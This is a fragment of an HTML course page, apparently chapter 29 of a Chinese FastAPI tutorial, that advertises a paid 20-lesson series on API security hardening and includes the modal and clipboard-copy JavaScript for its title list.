+        <div class="kp-reco-reason"><div class="reason-head">💡 本系列课推荐理由</div><div class="reason-body"><div class="reason-para">本章带你认识了SQL注入、CSRF与XSS以及HTTPS与安全头的防护要点，但仅停留在概念层面，真正上线时面对注入绕过、跨站脚本与证书配置仍会手足无措。</div><div class="reason-para">这套系列课把零散的防护点串成可落地的防线，从识别攻击面到配置传输加密逐层推进，让你从知道要防到能独立给一套FastAPI接口做安全加固，交付经得起渗透测试的服务。</div></div></div>
+    </div>
+<div class="series-modal" id="series-modal">
+    <div class="series-modal-dialog">
+        <div class="series-modal-header">
+            <h3 id="series-modal-title">系列课目录</h3>
+            <button type="button" class="series-modal-close" id="series-modal-close">✕</button>
+        </div>
+        <div class="series-modal-body" id="series-modal-body"></div>
+        <div class="series-modal-footer">
+            <button type="button" class="series-copy-all" id="series-copy-all"><svg viewBox="0 0 24 24" width="17" height="17" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"></rect><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"></path></svg>点击一键复制系列课全部标题</button>
+            <div class="series-buy-lead">将系列课标题发给我们，购买相应系列课</div>
+            <div class="series-buy-note">系列课原价198元（9.9元×20门=198元），打包5折购买，仅售 99元（立省一半）</div>
+        </div>
+    </div>
+</div>
+<div class="copy-toast" id="copy-toast"></div>
+<script type="application/json" id="series-reco-data">[{"kp": "FastAPI接口安全防护与攻击拦截实战演练", "industry": "", "titles": ["FastAPI接口安全防护体系零基础入门", "SQL注入原理与参数化查询快速上手", "跨站请求伪造与跨站脚本攻击入门", "HTTPS传输加密与证书配置轻松入门", "安全响应头与内容策略轻松上手", "接口输入校验与攻击面识别快速入门", "FastAPI依赖注入实现权限校验精讲", "SQL注入绕过手法与防御要点深度解析", "CSRF令牌机制与同源策略核心解析", "XSS过滤与输出转义方法全面详解", "安全响应头与内容安全策略深度剖析", "HTTPS证书链与双向认证核心剖析", "请求限流与暴力破解防护从入门到精通", "接口注入漏洞排查与修复实战", "跨站脚本攻击案例复盘与防御落地实战", "CSRF防护失效诊断与避坑实战演练", "HTTPS配置异常分析与证书排查实战详解", "安全响应头缺失问题诊断专项实战", "身份认证与越权访问案例实战", "FastAPI接口全链路安全加固综合实战"], "levels": ["入门", "入门", "入门", "入门", "入门", "入门", "进阶", "进阶", "进阶", "进阶", "进阶", "进阶", "进阶", "实战", "实战", "实战", "实战", "实战", "实战", "实战"], "outcome": "学完能够识别FastAPI接口的注入与跨站攻击面，独立编写参数化查询与输入校验，配置CORS与安全响应头，完成HTTPS证书与传输加密部署，并搭建一套可复用的接口安全防护流程。", "course": "Web框架FastAPI核心概念通识", "lesson": 29}]</script>
+<script>(function(){
+  var dataEl = document.getElementById('series-reco-data');
+  var reco = [];
+  try { reco = JSON.parse(dataEl.textContent); } catch (e) { reco = []; }
+  var modal = document.getElementById('series-modal');
+  var titleEl = document.getElementById('series-modal-title');
+  var bodyEl = document.getElementById('series-modal-body');
+  var copyAllBtn = document.getElementById('series-copy-all');
+  var toast = document.getElementById('copy-toast');
+  if (!modal) return;
+  var currentIdx = null;
+  function esc(s){ return String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;'); }
+  function openModal(){ modal.classList.add('open'); document.body.style.overflow = 'hidden'; }
+  function closeModal(){ modal.classList.remove('open'); document.body.style.overflow = ''; }
+  function openKp(i){
+    if (!reco[i]) return;
+    currentIdx = i;
+    var entry = reco[i];
+    var srcTxt = '';
+    if (entry.course) {
+      srcTxt = '课程来源：《' + esc(entry.course) + '》'
+             + (entry.lesson ? ('第' + entry.lesson + '章节') : '');
+    }
+    titleEl.innerHTML = '<span class="series-modal-kp">' + esc(entry.kp) + '</span>'
+                      + '<span class="series-modal-sub">' + srcTxt + '</span>';
+    var items = '';
+    if (entry.outcome) {
+      items += '<div class="series-outcome">'
+             + '<div class="series-outcome-head">🎯 本系列课学习收获</div>'
+             + '<div class="series-outcome-body">' + esc(entry.outcome) + '</div>'
+             + '</div>';
+    }
+    for (var j = 0; j < entry.titles.length; j++) {
+      var lvl = (entry.levels && entry.levels[j]) ? entry.levels[j] : '';
+      var lvlCls = lvl === '入门' ? 'lvl-intro' : (lvl === '进阶' ? 'lvl-adv' : (lvl === '实战' ? 'lvl-prac' : ''));
+      items += '<div class="series-title-item"><span class="idx">' + (j+1) + '</span>'
+             + '<span class="t">' + esc(entry.titles[j]) + '</span>'
+             + (lvlCls ? '<span class="lvl ' + lvlCls + '">' + esc(lvl) + '</span>' : '')
+             + '</div>';
+    }
+    bodyEl.innerHTML = items;
+    openModal();
+  }
+  document.querySelectorAll('.kp-chip').forEach(function(c){
+    c.addEventListener('click', function(){ openKp(parseInt(c.getAttribute('data-idx'), 10)); });
+  });
+  var closeBtn = document.getElementById('series-modal-close');
+  if (closeBtn) closeBtn.addEventListener('click', closeModal);
+  modal.addEventListener('click', function(e){ if (e.target === modal) closeModal(); });
+  document.addEventListener('keydown', function(e){ if (e.key === 'Escape') closeModal(); });
+  var toastTimer = null;
+  function showToast(msg){
+    toast.textContent = msg;
+    toast.classList.add('show');
+    if (toastTimer) clearTimeout(toastTimer);
+    toastTimer = setTimeout(function(){ toast.classList.remove('show'); }, 2400);
+  }
+  function copyText(text){
+    var n = text.split('\n').filter(function(l){ return l && l.indexOf('课程来源：') !== 0; }).length;
+    function fallback(){
+      var ta = document.createElement('textarea');
+      ta.value = text;
+      ta.setAttribute('readonly', '');
+      ta.style.position = 'fixed';
+      ta.style.top = '0';
+      ta.style.left = '-9999px';
+      document.body.appendChild(ta);
+      ta.focus();
+      ta.select();
+      var ok = false;
+      try { ok = document.execCommand('copy'); } catch (e) {}
+      document.body.removeChild(ta);
+      showToast(ok ? '已复制 ' + n + ' 门课程标题' : '复制失败，请长按手动复制');
+    }
+    if (navigator.clipboard && navigator.clipboard.writeText) {
+      navigator.clipboard.writeText(text).then(function(){ showToast('已复制 ' + n + ' 门课程标题'); }).catch(fallback);
+    } else {
+      fallback();
+    }
+  }
+  if (copyAllBtn) copyAllBtn.addEventListener('click', function(){
+    if (currentIdx == null || !reco[currentIdx]) return;
+    var entry = reco[currentIdx];
+    // 行业领域前缀随标题回流，让后续生成目录/内容时能锁定行业、不偏离
+    var kpLabel = entry.industry ? (entry.industry + '：' + entry.kp) : entry.kp;
+    var lines = [];
+    // 首行「来源课程」标识：顾客发回来时即使被平台截断，也能定位到哪门课第几章
+    if (entry.course) {
+      lines.push('课程来源：《' + entry.course + '》' + (entry.lesson ? ('第' + entry.lesson + '章节') : ''));
+    }
+    for (var j = 0; j < entry.titles.length; j++) {
+      var lvl = (entry.levels && entry.levels[j]) ? entry.levels[j] : '';
+      lines.push('【' + kpLabel + '】【' + lvl + '】 ' + entry.titles[j]);
+    }
+    copyText(lines.join('\n'));
+  });
+})();</script>
+        <div class="footer-nav"> <a href="28.html">← 上一章节</a> <a href="index.html">📖 返回目录</a> <a href="30.html">下一章节 →</a> </div>
+        <div class="wechat-cta"><a href="https://docs.qq.com/doc/DUHdQUWdOdXJEQkJr" target="_blank">👉点击链接，贴合职场需求精进能力</a></div>
+    </div>
+</div>
+</div>
+</body>
+</html>
